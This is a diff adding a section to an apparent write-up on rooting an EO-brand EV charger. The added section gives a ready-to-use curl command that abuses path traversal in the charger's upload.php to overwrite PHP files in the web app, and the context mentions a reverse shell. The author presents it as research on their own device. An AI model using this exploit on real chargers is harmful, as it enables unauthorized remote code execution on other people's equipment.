@@ -65,3 +65,13 @@ This is accessible from the web interface. So the exploit now consists of patchi
 Files in the /dl directory do not persist, but copying after the reverse shell is onboard is easy enough.
 
 This exploit requires you to know the Wi-Fi access password which is printed inside the charger case.  It could be done by a bad actor, but would require disassembly of the unit.
+
+I have found in at least one case that the first method for an exploit did not work, and a backtracking attack worked instead.  This seemed to be because files were placed in /mnt/update instead of ./dl.  So, I've found instead this works well:
+
+```
+curl -X POST -F "fileName=../../etc/ray-webapp/name_of_target_file.php" -F "afile=@name_of_target_file.php" -H 'Cookie: PHPSESSID=<cookie session id>'  https://10.10.10.1/update/upload.php --insecure -i
+```
+
+P.S. Thanks to EO for including helpful error messages in their PHP such as 
+
+```<b>Warning</b>:  fopen(/mnt/update//etc/ray-webapp/test.php): Failed to open stream: No such file or directory in <b>/etc/ray-webapp/update/upload.php</b> on line <b>59</b>```
